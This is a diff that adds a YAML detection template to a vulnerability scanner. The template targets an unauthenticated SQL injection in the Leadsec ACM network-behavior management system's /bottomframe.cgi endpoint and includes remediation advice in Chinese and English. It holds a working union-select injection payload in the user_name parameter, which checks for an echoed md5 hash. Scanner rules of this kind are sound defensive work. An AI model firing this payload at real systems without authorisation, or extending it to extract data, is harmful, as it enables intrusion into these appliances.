@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0515
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /bottomframe.cgi
+    Headers: ""
+    PostData: ""
+    AdditionalParams: $inj=%27))%20union%20select%20md5(1)%23
+    Remark: 对 user_name 注入 union select md5(1)，验证是否拼接 SQL 并回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: c4ca4238a0b923820dcc509a6f75849b
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网御ACM bottomframe.cgi SQL注入
+    Description: |-
+      网御 ACM 上网行为管理系统的 /bottomframe.cgi 接口（未鉴权）的 user_name 参数直接拼进
+      SQL：注入 ')) union select md5(1)# 后页面回显 md5("1") 的十六进制。
+      （**union 回显判定**）：响应命中 c4ca4238a0b923820dcc509a6f75849b 即判定。
+      已知边界：非 MySQL 后端 md5() 函数不可用（漏报）；自定义错误页吞回显漏报。
+    Solution: 升级网御 ACM 到官方修复版本；user_name 参数化查询；接口增加鉴权。
+    AffectedProducts: 网御星云 ACM 上网行为管理系统
+  en:
+    Name: Leadsec ACM bottomframe.cgi SQL Injection
+    Description: |-
+      The /bottomframe.cgi endpoint of the Leadsec ACM network-behavior management system
+      (unauthenticated) concatenates the user_name parameter into SQL: injecting ')) union select md5(1)# makes
+      the page echo the md5("1") hex.
+      Judgment basis (**union echo judgment**): the response containing c4ca4238a0b923820dcc509a6f75849b
+      confirms it.
+      Known limitations: non-MySQL backends lack md5() (miss); custom error pages swallow the echo.
+    Solution: Upgrade Leadsec ACM to the official fixed version; parameterize user_name; add authentication.
+    AffectedProducts: Leadsec (Leadsec/网御星云) ACM network-behavior management system
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
